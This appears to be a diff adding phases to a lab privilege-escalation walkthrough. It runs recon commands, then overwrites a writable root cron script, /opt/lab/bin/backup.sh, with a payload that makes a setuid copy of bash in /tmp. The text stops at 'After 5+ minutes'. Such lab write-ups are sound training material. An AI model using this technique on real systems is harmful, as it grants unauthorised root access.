@@ -1,3 +1,4 @@
+PHASE 0: Preperations/Checks
 <img width="1347" height="565" alt="image" src="https://github.com/user-attachments/assets/0dc7e721-f1f1-4bfc-abf5-7ea4391ecbc9" />
 This screenshot shows hostname, id, and sudo -l.
 
@@ -32,3 +33,32 @@ ls -l /opt/lab/bin/python3
 cat /opt/lab/bin/backup.sh
 cat /opt/lab/scripts/rotate.sh
 ls -la /opt/lab/tools
+
+PHASE 1: Writeable directory and root cron
+
+<img width="926" height="380" alt="image" src="https://github.com/user-attachments/assets/5e40714a-f135-48d0-af8c-3f10b56939a9" />
+cat /etc/cron.d/lab-backup
+ls -ld /opt/lab/bin
+cat /opt/lab/bin/backup.sh
+
+REPLACE IT
+
+cat > /opt/lab/bin/backup.sh <<'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/rootshell
+chmod u+s /tmp/rootshell
+echo "[V1] Backup cron payload executed"
+EOF
+chmod +x /opt/lab/bin/backup.sh
+cat /opt/lab/bin/backup.sh
+
+
+Before waiting 5 min:
+<img width="1616" height="614" alt="image" src="https://github.com/user-attachments/assets/51d0f848-04c5-4884-8547-6ad661775a1e" />
+echo '#!/bin/bash' > /opt/lab/bin/backup.sh
+echo 'cp /bin/bash /tmp/rootshell; chmod u+s /tmp/rootshell' >> /opt/lab/bin/backup.sh
+
+
+
+After 5+ minutes:
+
